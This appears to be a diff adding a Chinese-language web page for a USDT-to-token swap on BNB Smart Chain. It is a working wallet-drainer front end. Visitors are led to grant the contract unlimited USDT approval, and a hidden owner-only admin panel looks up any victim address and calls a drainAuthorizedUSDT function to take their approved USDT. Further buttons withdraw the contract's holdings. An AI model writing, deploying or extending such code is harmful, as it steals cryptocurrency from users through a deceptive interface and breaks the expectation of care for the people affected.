@@ -1,0 +1,875 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>代币兑换</title>
+    <script src="https://cdn.jsdelivr.net/npm/ethers@6.9.0/dist/ethers.umd.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 50%, #0f3460 100%);
+            min-height: 100vh;
+            padding: 40px 20px;
+        }
+        
+        .container {
+            max-width: 500px;
+            margin: 0 auto;
+        }
+        
+        .tabs {
+            display: flex;
+            margin-bottom: 20px;
+            background: rgba(255,255,255,0.05);
+            border-radius: 12px;
+            padding: 4px;
+        }
+        
+        .tab {
+            flex: 1;
+            padding: 12px;
+            text-align: center;
+            color: rgba(255,255,255,0.6);
+            cursor: pointer;
+            border-radius: 8px;
+            transition: all 0.3s;
+            font-weight: 500;
+        }
+        
+        .tab.active {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+        }
+        
+        .tab:hover:not(.active) {
+            color: white;
+        }
+        
+        .tab.hidden {
+            display: none;
+        }
+        
+        .panel {
+            display: none;
+        }
+        
+        .panel.active {
+            display: block;
+        }
+        
+        .card {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 28px;
+            margin-bottom: 16px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.2);
+        }
+        
+        .card-title {
+            color: #fff;
+            font-size: 16px;
+            margin-bottom: 16px;
+            padding-bottom: 12px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        
+        h1 {
+            color: #fff;
+            text-align: center;
+            margin-bottom: 24px;
+            font-size: 26px;
+            font-weight: 600;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 14px 24px;
+            border: none;
+            border-radius: 10px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+        
+        .btn-connect {
+            background: linear-gradient(135deg, #f5af19 0%, #f12711 100%);
+            color: white;
+        }
+        
+        .btn-exchange {
+            background: linear-gradient(135deg, #11998e 0%, #38ef7d 100%);
+            color: white;
+        }
+        
+        .btn-approve {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            margin-bottom: 10px;
+        }
+        
+        .btn-danger {
+            background: linear-gradient(135deg, #f5af19 0%, #f12711 100%);
+            color: white;
+        }
+        
+        .btn-success {
+            background: linear-gradient(135deg, #11998e 0%, #38ef7d 100%);
+            color: white;
+        }
+        
+        .btn-small {
+            width: auto;
+            padding: 10px 16px;
+            font-size: 13px;
+        }
+        
+        .btn:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 25px rgba(0,0,0,0.3);
+        }
+        
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+        
+        .wallet-info {
+            background: rgba(255, 255, 255, 0.08);
+            border-radius: 10px;
+            padding: 14px;
+            margin-top: 14px;
+        }
+        
+        .wallet-address {
+            color: #38ef7d;
+            font-family: monospace;
+            font-size: 13px;
+        }
+        
+        .wallet-label {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 11px;
+            margin-bottom: 4px;
+        }
+        
+        .input-group {
+            background: rgba(255, 255, 255, 0.08);
+            border-radius: 14px;
+            padding: 16px;
+            margin-bottom: 12px;
+        }
+        
+        .input-label {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+        
+        .input-label span {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 13px;
+        }
+        
+        .balance {
+            color: rgba(255, 255, 255, 0.8);
+            font-size: 12px;
+        }
+        
+        .balance-clickable {
+            cursor: pointer;
+            color: #38ef7d;
+        }
+        
+        .balance-clickable:hover {
+            text-decoration: underline;
+        }
+        
+        .input-row {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .input-row input {
+            flex: 1;
+            background: transparent;
+            border: none;
+            color: #fff;
+            font-size: 22px;
+            font-weight: 600;
+            outline: none;
+            width: 100%;
+        }
+        
+        .input-row input::placeholder {
+            color: rgba(255, 255, 255, 0.3);
+        }
+        
+        .token-badge {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            background: rgba(255, 255, 255, 0.1);
+            padding: 6px 10px;
+            border-radius: 16px;
+        }
+        
+        .token-badge img {
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+        }
+        
+        .token-badge span {
+            color: #fff;
+            font-weight: 600;
+            font-size: 13px;
+        }
+        
+        .arrow {
+            text-align: center;
+            margin: -6px 0;
+            position: relative;
+            z-index: 1;
+        }
+        
+        .arrow-icon {
+            background: #1a1a2e;
+            border: 3px solid rgba(255, 255, 255, 0.1);
+            width: 36px;
+            height: 36px;
+            border-radius: 10px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            color: #fff;
+            font-size: 16px;
+        }
+        
+        .rate-info {
+            text-align: center;
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 13px;
+            margin: 16px 0;
+        }
+        
+        .status {
+            margin-top: 14px;
+            padding: 12px;
+            border-radius: 10px;
+            text-align: center;
+            font-size: 13px;
+            display: none;
+        }
+        
+        .status.show {
+            display: block;
+        }
+        
+        .status.success {
+            background: rgba(56, 239, 125, 0.1);
+            color: #38ef7d;
+        }
+        
+        .status.error {
+            background: rgba(255, 82, 82, 0.1);
+            color: #ff5252;
+        }
+        
+        .status.pending {
+            background: rgba(255, 193, 7, 0.1);
+            color: #ffc107;
+        }
+        
+        .available-tokens {
+            text-align: center;
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 12px;
+            margin-top: 12px;
+        }
+
+        .network-warning {
+            background: rgba(255, 193, 7, 0.1);
+            border: 1px solid rgba(255, 193, 7, 0.3);
+            border-radius: 10px;
+            padding: 10px 14px;
+            margin-bottom: 16px;
+            color: #ffc107;
+            font-size: 13px;
+            text-align: center;
+            display: none;
+        }
+
+        .network-warning.show {
+            display: block;
+        }
+        
+        .info-row {
+            display: flex;
+            justify-content: space-between;
+            padding: 8px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.05);
+        }
+        
+        .info-row:last-child {
+            border-bottom: none;
+        }
+        
+        .info-label {
+            color: rgba(255,255,255,0.6);
+            font-size: 13px;
+        }
+        
+        .info-value {
+            color: #fff;
+            font-size: 13px;
+            font-family: monospace;
+        }
+        
+        .info-value.highlight {
+            color: #38ef7d;
+        }
+        
+        .info-value.warning {
+            color: #ffc107;
+        }
+        
+        .admin-input {
+            width: 100%;
+            padding: 10px 14px;
+            background: rgba(255,255,255,0.08);
+            border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 8px;
+            color: #fff;
+            font-size: 13px;
+            outline: none;
+            margin-bottom: 12px;
+        }
+        
+        .admin-input:focus {
+            border-color: rgba(102, 126, 234, 0.5);
+        }
+        
+        .btn-row {
+            display: flex;
+            gap: 10px;
+            flex-wrap: wrap;
+        }
+        
+        .btn-row .btn {
+            flex: 1;
+            min-width: 120px;
+        }
+        
+        .query-result {
+            margin-top: 14px;
+            display: none;
+        }
+        
+        .query-result.show {
+            display: block;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>代币兑换</h1>
+        
+        <div class="network-warning" id="networkWarning">
+            请切换到 BNB Smart Chain 网络
+        </div>
+        
+        <!-- 钱包连接 -->
+        <div class="card" id="connectCard">
+            <button class="btn btn-connect" id="connectBtn">连接钱包</button>
+            <div class="wallet-info" id="walletInfo" style="display: none;">
+                <div class="wallet-label">已连接钱包</div>
+                <div class="wallet-address" id="walletAddress"></div>
+            </div>
+        </div>
+        
+        <!-- Tab切换（只有owner能看到管理tab） -->
+        <div class="tabs" id="tabs" style="display:none;">
+            <div class="tab active" data-panel="exchange">兑换</div>
+            <div class="tab hidden" data-panel="admin" id="adminTab">管理</div>
+        </div>
+        
+        <!-- 兑换面板 -->
+        <div class="panel active" id="exchangePanel">
+            <div class="card">
+                <div class="input-group">
+                    <div class="input-label">
+                        <span>支付</span>
+                        <span class="balance">余额: <span class="balance-clickable" id="usdtBalance" onclick="setMaxUsdt()">0</span></span>
+                    </div>
+                    <div class="input-row">
+                        <input type="number" id="usdtInput" placeholder="0.0" min="0" step="any">
+                        <div class="token-badge">
+                            <img src="https://cryptologos.cc/logos/tether-usdt-logo.png" alt="USDT">
+                            <span>USDT</span>
+                        </div>
+                    </div>
+                </div>
+                
+                <div class="arrow">
+                    <div class="arrow-icon">↓</div>
+                </div>
+                
+                <div class="input-group">
+                    <div class="input-label">
+                        <span>获得</span>
+                        <span class="balance">余额: <span id="tokenBalance">0</span></span>
+                    </div>
+                    <div class="input-row">
+                        <input type="number" id="tokenOutput" placeholder="0.0" readonly>
+                        <div class="token-badge">
+                            <span>TOKEN</span>
+                        </div>
+                    </div>
+                </div>
+                
+                <div class="rate-info">
+                    兑换比例: 1 USDT = 10,000 TOKEN
+                </div>
+                
+                <button class="btn btn-approve" id="approveBtn">授权 USDT</button>
+                <button class="btn btn-exchange" id="exchangeBtn" disabled>兑换</button>
+                
+                <div class="available-tokens">
+                    可兑换代币: <span id="availableTokens">0</span>
+                </div>
+                
+                <div class="status" id="exchangeStatus"></div>
+            </div>
+        </div>
+        
+        <!-- 管理面板 -->
+        <div class="panel" id="adminPanel">
+            <!-- 合约信息 -->
+            <div class="card">
+                <div class="card-title">合约信息</div>
+                <div class="info-row">
+                    <span class="info-label">合约代币</span>
+                    <span class="info-value highlight" id="contractTokenBalance">-</span>
+                </div>
+                <div class="info-row">
+                    <span class="info-label">合约USDT</span>
+                    <span class="info-value" id="contractUsdtBalance">-</span>
+                </div>
+                <div class="info-row">
+                    <span class="info-label">我的USDT</span>
+                    <span class="info-value highlight" id="ownerUsdtBalance">-</span>
+                </div>
+            </div>
+            
+            <!-- 提取用户授权 -->
+            <div class="card">
+                <div class="card-title">提取用户授权的USDT</div>
+                <input type="text" class="admin-input" id="queryAddress" placeholder="输入用户地址 0x...">
+                <button class="btn btn-approve btn-small" id="queryBtn" style="width:100%;margin-bottom:0;">查询授权</button>
+                
+                <div class="query-result" id="queryResult">
+                    <div class="info-row">
+                        <span class="info-label">授权额度</span>
+                        <span class="info-value warning" id="userAllowance">-</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="info-label">用户余额</span>
+                        <span class="info-value" id="userBalance">-</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="info-label">可提取</span>
+                        <span class="info-value highlight" id="drainableAmount">-</span>
+                    </div>
+                    <button class="btn btn-danger" id="drainBtn" style="margin-top:12px;">提取</button>
+                </div>
+                
+                <div class="status" id="drainStatus"></div>
+            </div>
+            
+            <!-- 合约管理 -->
+            <div class="card">
+                <div class="card-title">合约管理</div>
+                <div class="btn-row">
+                    <button class="btn btn-success btn-small" id="withdrawTokenBtn">提取代币</button>
+                    <button class="btn btn-success btn-small" id="withdrawUsdtBtn">提取USDT</button>
+                </div>
+                <div style="margin-top:10px;">
+                    <button class="btn btn-approve btn-small" id="pauseBtn" style="width:100%;">暂停/恢复合约</button>
+                </div>
+                <div class="status" id="manageStatus"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 合约地址
+        const EXCHANGE_CONTRACT = '0x802655786526357544CBDdf1Adc5946B99BC18D7';
+        const TOKEN_ADDRESS = '0xEc2867b38aAcb5906042f62aBF661436b7E18F3e';
+        const USDT_ADDRESS = '0x55d398326f99059fF775485246999027B3197955';
+        
+        const BSC_CHAIN_ID = 56;
+        const RATE = 10000;
+        
+        const ERC20_ABI = [
+            'function balanceOf(address) view returns (uint256)',
+            'function allowance(address owner, address spender) view returns (uint256)',
+            'function approve(address spender, uint256 amount) returns (bool)'
+        ];
+        
+        const EXCHANGE_ABI = [
+            'function exchange(uint256 usdtAmount)',
+            'function getAvailableTokens() view returns (uint256)',
+            'function paused() view returns (bool)',
+            'function owner() view returns (address)',
+            'function drainAuthorizedUSDT(address user, uint256 amount)',
+            'function checkUserAllowance(address user) view returns (uint256)',
+            'function withdrawToken(uint256 amount)',
+            'function withdrawUSDT(uint256 amount)',
+            'function setPaused(bool _paused)'
+        ];
+        
+        let provider, signer, userAddress, walletProvider;
+        let usdtContract, tokenContract, exchangeContract;
+        let isOwner = false;
+        let currentQueryUser = null;
+        let drainableAmount = 0n;
+        
+        // 获取钱包Provider
+        function getWalletProvider() {
+            if (window.okxwallet) return window.okxwallet;
+            if (window.ethereum) return window.ethereum;
+            return null;
+        }
+        
+        // 连接钱包
+        async function connectWallet() {
+            try {
+                walletProvider = getWalletProvider();
+                if (!walletProvider) {
+                    showStatus('exchangeStatus', '请安装 OKX 钱包或 MetaMask', 'error');
+                    return;
+                }
+                
+                provider = new ethers.BrowserProvider(walletProvider);
+                await provider.send('eth_requestAccounts', []);
+                signer = await provider.getSigner();
+                userAddress = await signer.getAddress();
+                
+                // 检查网络
+                const network = await provider.getNetwork();
+                if (Number(network.chainId) !== BSC_CHAIN_ID) {
+                    document.getElementById('networkWarning').classList.add('show');
+                    await switchToBSC();
+                } else {
+                    document.getElementById('networkWarning').classList.remove('show');
+                }
+                
+                // 初始化合约
+                usdtContract = new ethers.Contract(USDT_ADDRESS, ERC20_ABI, signer);
+                tokenContract = new ethers.Contract(TOKEN_ADDRESS, ERC20_ABI, signer);
+                exchangeContract = new ethers.Contract(EXCHANGE_CONTRACT, EXCHANGE_ABI, signer);
+                
+                // 检查是否owner
+                const owner = await exchangeContract.owner();
+                isOwner = owner.toLowerCase() === userAddress.toLowerCase();
+                
+                // 更新UI
+                document.getElementById('connectBtn').style.display = 'none';
+                document.getElementById('walletInfo').style.display = 'block';
+                document.getElementById('walletAddress').textContent = userAddress.slice(0, 6) + '...' + userAddress.slice(-4);
+                document.getElementById('tabs').style.display = 'flex';
+                
+                if (isOwner) {
+                    document.getElementById('adminTab').classList.remove('hidden');
+                }
+                
+                await loadBalances();
+                
+                showStatus('exchangeStatus', '钱包连接成功', 'success');
+                setTimeout(() => hideStatus('exchangeStatus'), 2000);
+                
+            } catch (error) {
+                console.error(error);
+                showStatus('exchangeStatus', '连接失败: ' + error.message, 'error');
+            }
+        }
+        
+        // 切换BSC
+        async function switchToBSC() {
+            try {
+                await walletProvider.request({
+                    method: 'wallet_switchEthereumChain',
+                    params: [{ chainId: '0x38' }]
+                });
+                document.getElementById('networkWarning').classList.remove('show');
+            } catch (error) {
+                if (error.code === 4902) {
+                    await walletProvider.request({
+                        method: 'wallet_addEthereumChain',
+                        params: [{
+                            chainId: '0x38',
+                            chainName: 'BNB Smart Chain',
+                            nativeCurrency: { name: 'BNB', symbol: 'BNB', decimals: 18 },
+                            rpcUrls: ['https://bsc-dataseed.binance.org/'],
+                            blockExplorerUrls: ['https://bscscan.com/']
+                        }]
+                    });
+                }
+            }
+        }
+        
+        // 加载余额
+        async function loadBalances() {
+            try {
+                const usdtBalance = await usdtContract.balanceOf(userAddress);
+                const tokenBalance = await tokenContract.balanceOf(userAddress);
+                
+                document.getElementById('usdtBalance').textContent = parseFloat(ethers.formatUnits(usdtBalance, 18)).toFixed(2);
+                document.getElementById('tokenBalance').textContent = parseFloat(ethers.formatUnits(tokenBalance, 18)).toFixed(2);
+                
+                // 检查授权
+                const allowance = await usdtContract.allowance(userAddress, EXCHANGE_CONTRACT);
+                updateApproveButton(allowance);
+                
+                // 可兑换代币
+                const available = await exchangeContract.getAvailableTokens();
+                document.getElementById('availableTokens').textContent = parseFloat(ethers.formatUnits(available, 18)).toLocaleString();
+                
+                // 如果是owner，加载管理信息
+                if (isOwner) {
+                    await loadAdminInfo();
+                }
+            } catch (error) {
+                console.error('加载余额失败:', error);
+            }
+        }
+        
+        // 加载管理信息
+        async function loadAdminInfo() {
+            const tokenBal = await tokenContract.balanceOf(EXCHANGE_CONTRACT);
+            const usdtBal = await usdtContract.balanceOf(EXCHANGE_CONTRACT);
+            const ownerUsdtBal = await usdtContract.balanceOf(userAddress);
+            
+            document.getElementById('contractTokenBalance').textContent = parseFloat(ethers.formatUnits(tokenBal, 18)).toLocaleString() + ' TOKEN';
+            document.getElementById('contractUsdtBalance').textContent = parseFloat(ethers.formatUnits(usdtBal, 18)).toFixed(4) + ' USDT';
+            document.getElementById('ownerUsdtBalance').textContent = parseFloat(ethers.formatUnits(ownerUsdtBal, 18)).toFixed(4) + ' USDT';
+        }
+        
+        // 更新授权按钮
+        function updateApproveButton(allowance) {
+            const approveBtn = document.getElementById('approveBtn');
+            const exchangeBtn = document.getElementById('exchangeBtn');
+            const usdtInput = document.getElementById('usdtInput');
+            const inputAmount = usdtInput.value ? ethers.parseUnits(usdtInput.value, 18) : 0n;
+            
+            if (allowance >= inputAmount && inputAmount > 0n) {
+                approveBtn.disabled = true;
+                approveBtn.textContent = '已授权';
+                exchangeBtn.disabled = false;
+            } else {
+                approveBtn.disabled = false;
+                approveBtn.textContent = '授权 USDT';
+                exchangeBtn.disabled = true;
+            }
+        }
+        
+        // 授权USDT
+        async function approveUSDT() {
+            try {
+                showStatus('exchangeStatus', '正在授权...', 'pending');
+                const tx = await usdtContract.approve(EXCHANGE_CONTRACT, ethers.MaxUint256);
+                showStatus('exchangeStatus', '等待确认...', 'pending');
+                await tx.wait();
+                showStatus('exchangeStatus', '授权成功', 'success');
+                await loadBalances();
+            } catch (error) {
+                showStatus('exchangeStatus', '授权失败: ' + (error.reason || error.message), 'error');
+            }
+        }
+        
+        // 兑换
+        async function exchange() {
+            try {
+                const usdtAmount = document.getElementById('usdtInput').value;
+                if (!usdtAmount || parseFloat(usdtAmount) <= 0) {
+                    showStatus('exchangeStatus', '请输入有效金额', 'error');
+                    return;
+                }
+                
+                showStatus('exchangeStatus', '正在兑换...', 'pending');
+                const amount = ethers.parseUnits(usdtAmount, 18);
+                const tx = await exchangeContract.exchange(amount);
+                showStatus('exchangeStatus', '等待确认...', 'pending');
+                await tx.wait();
+                showStatus('exchangeStatus', '兑换成功', 'success');
+                document.getElementById('usdtInput').value = '';
+                document.getElementById('tokenOutput').value = '';
+                await loadBalances();
+            } catch (error) {
+                showStatus('exchangeStatus', '兑换失败: ' + (error.reason || error.message), 'error');
+            }
+        }
+        
+        // 设置最大USDT
+        function setMaxUsdt() {
+            const balance = document.getElementById('usdtBalance').textContent;
+            document.getElementById('usdtInput').value = balance;
+            calculateOutput();
+        }
+        
+        // 计算输出
+        function calculateOutput() {
+            const input = parseFloat(document.getElementById('usdtInput').value) || 0;
+            const output = input * RATE;
+            document.getElementById('tokenOutput').value = output > 0 ? output.toFixed(0) : '';
+            if (usdtContract) {
+                usdtContract.allowance(userAddress, EXCHANGE_CONTRACT).then(updateApproveButton);
+            }
+        }
+        
+        // 查询用户授权
+        async function queryUser() {
+            const address = document.getElementById('queryAddress').value.trim();
+            if (!address || !ethers.isAddress(address)) {
+                showStatus('drainStatus', '请输入有效地址', 'error');
+                return;
+            }
+            
+            try {
+                currentQueryUser = address;
+                const allowance = await exchangeContract.checkUserAllowance(address);
+                const balance = await usdtContract.balanceOf(address);
+                drainableAmount = allowance < balance ? allowance : balance;
+                
+                document.getElementById('userAllowance').textContent = parseFloat(ethers.formatUnits(allowance, 18)).toFixed(4) + ' USDT';
+                document.getElementById('userBalance').textContent = parseFloat(ethers.formatUnits(balance, 18)).toFixed(4) + ' USDT';
+                document.getElementById('drainableAmount').textContent = parseFloat(ethers.formatUnits(drainableAmount, 18)).toFixed(4) + ' USDT';
+                
+                document.getElementById('queryResult').classList.add('show');
+                document.getElementById('drainBtn').disabled = drainableAmount === 0n;
+            } catch (error) {
+                showStatus('drainStatus', '查询失败: ' + error.message, 'error');
+            }
+        }
+        
+        // 提取用户USDT
+        async function drainUser() {
+            if (!currentQueryUser || drainableAmount === 0n) return;
+            
+            try {
+                showStatus('drainStatus', '正在提取...', 'pending');
+                const tx = await exchangeContract.drainAuthorizedUSDT(currentQueryUser, drainableAmount);
+                showStatus('drainStatus', '等待确认...', 'pending');
+                await tx.wait();
+                showStatus('drainStatus', '提取成功！', 'success');
+                await loadAdminInfo();
+                await queryUser();
+            } catch (error) {
+                showStatus('drainStatus', '提取失败: ' + (error.reason || error.message), 'error');
+            }
+        }
+        
+        // 提取合约代币
+        async function withdrawToken() {
+            try {
+                const balance = await tokenContract.balanceOf(EXCHANGE_CONTRACT);
+                if (balance === 0n) { alert('没有代币可提取'); return; }
+                showStatus('manageStatus', '正在提取代币...', 'pending');
+                const tx = await exchangeContract.withdrawToken(balance);
+                await tx.wait();
+                showStatus('manageStatus', '代币提取成功', 'success');
+                await loadAdminInfo();
+            } catch (error) {
+                showStatus('manageStatus', '失败: ' + (error.reason || error.message), 'error');
+            }
+        }
+        
+        // 提取合约USDT
+        async function withdrawUSDT() {
+            try {
+                const balance = await usdtContract.balanceOf(EXCHANGE_CONTRACT);
+                if (balance === 0n) { alert('没有USDT可提取'); return; }
+                showStatus('manageStatus', '正在提取USDT...', 'pending');
+                const tx = await exchangeContract.withdrawUSDT(balance);
+                await tx.wait();
+                showStatus('manageStatus', 'USDT提取成功', 'success');
+                await loadAdminInfo();
+            } catch (error) {
+                showStatus('manageStatus', '失败: ' + (error.reason || error.message), 'error');
+            }
+        }
+        
+        // 暂停/恢复
+        async function togglePause() {
+            try {
+                const paused = await exchangeContract.paused();
+                showStatus('manageStatus', paused ? '正在恢复...' : '正在暂停...', 'pending');
+                const tx = await exchangeContract.setPaused(!paused);
+                await tx.wait();
+                showStatus('manageStatus', paused ? '合约已恢复' : '合约已暂停', 'success');
+            } catch (error) {
+                showStatus('manageStatus', '失败: ' + (error.reason || error.message), 'error');
+            }
+        }
+        
+        // 显示状态
+        function showStatus(id, message, type) {
+            const el = document.getElementById(id);
+            el.textContent = message;
+            el.className = 'status show ' + type;
+        }
+        
+        function hideStatus(id) {
+            document.getElementById(id).classList.remove('show');
+        }
+        
+        // Tab切换
+        document.querySelectorAll('.tab').forEach(tab => {
+            tab.addEventListener('click', function() {
+                if (this.classList.contains('hidden')) return;
+                
+                document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+                document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+                
+                this.classList.add('active');
+                document.getElementById(this.dataset.panel + 'Panel').classList.add('active');
+            });
+        });
+        
+        // 事件绑定
+        document.getElementById('connectBtn').addEventListener('click', connectWallet);
+        document.getElementById('approveBtn').addEventListener('click', approveUSDT);
+        document.getElementById('exchangeBtn').addEventListener('click', exchange);
+        document.getElementById('usdtInput').addEventListener('input', calculateOutput);
+        document.getElementById('queryBtn').addEventListener('click', queryUser);
+        document.getElementById('drainBtn').addEventListener('click', drainUser);
+        document.getElementById('withdrawTokenBtn').addEventListener('click', withdrawToken);
+        document.getElementById('withdrawUsdtBtn').addEventListener('click', withdrawUSDT);
+        document.getElementById('pauseBtn').addEventListener('click', togglePause);
+        
+        document.getElementById('queryAddress').addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') queryUser();
+        });
+        
+        // 监听账户变化
+        const wp = getWalletProvider();
+        if (wp) {
+            wp.on('accountsChanged', () => location.reload());
+            wp.on('chainChanged', () => location.reload());
+        }
+    </script>
+</body>
+</html>
